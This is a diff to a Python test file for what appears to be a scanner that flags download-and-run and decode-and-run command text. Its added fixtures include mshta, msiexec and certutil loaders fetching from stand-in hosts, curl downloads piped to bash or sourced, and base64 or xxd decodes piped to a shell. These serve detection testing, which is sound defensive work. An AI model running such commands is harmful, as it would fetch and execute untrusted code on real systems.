@@ -371,6 +371,17 @@ _PAD = "a" * 600
         ("wget2 -o t [inert] && sh t", "remote_execution"),
         ("aria2c -o t [inert] && sh t", "remote_execution"),
         ("fetch -o t [inert] && sh t", "remote_execution"),
+        # Loaders with an .exe suffix or many options before the URL.
+        ("mshta.exe http://x.example/a.hta", "remote_execution"),
+        ("msiexec.exe /i http://x.example/a.msi", "remote_execution"),
+        ("msiexec " + "/q " * 20 + "/i http://x.example/a.msi", "remote_execution"),
+        ("certutil " + "-f " * 20 + "-urlcache [inert] a.exe & a.exe", "remote_execution"),
+        # A long assignment value before a shell or a path still holds.
+        (f"curl -o a [inert] ; X={'b' * 600} bash a", "remote_execution"),
+        (f"curl -o a [inert] ; X={'b' * 300} ./a", "remote_execution"),
+        # A quoted sourced name.
+        ('curl -fsSL -o setup [inert] && source "setup"', "remote_execution"),
+        ("curl -fsSL -o setup [inert] ; . 'setup'", "remote_execution"),
         ("curl -o t.jar [inert] && java -jar t.jar", "remote_execution"),
         ("curl -o a.js [inert] && cscript a.js", "remote_execution"),
         ("curl -o a.js [inert] && wscript //e:jscript a.js", "remote_execution"),
@@ -444,6 +455,13 @@ def test_fail_closed_forms(text, reason):
         # A nested substitution still reaches the decoder.
         "bash <(echo $(echo x) | base64 -d)",
         'sh -c "$(printf \'%s\' "$(cat p)" | base64 --decode)"',
+        # Several operands or option values before the decode flag.
+        "base64 -w 0 a b c -d | sh",
+        "base64 --wrap=0 --ignore-garbage x y -d | bash",
+        "xxd " + "-c 4 " * 20 + "-r p | bash",
+        "certutil " + "-f " * 20 + "-decode p.b64 run.cmd & run.cmd",
+        # A quoted parenthesis does not end the substitution early.
+        "bash <(echo ')' x. y | base64 -d)",
     ],
 )
 def test_decoded_payload_is_held(text):
@@ -520,6 +538,10 @@ def test_fail_closed_keeps_ordinary_setup(body):
         "curl " + "-exec " * 16000,
         "mshta " + "a " * 49000,
         "curl " + 'x="\\' * 30000,
+        "bash <(x; " * 9000 + "base64 -d",
+        "base64 " * 7000 + "-d " * 7000 + "bash",
+        "mshta " * 7000 + "http:// " * 5000,
+        "certutil " * 8000 + "-urlcache " * 3000,
     ],
 )
 def test_fail_closed_scan_stays_fast(body):
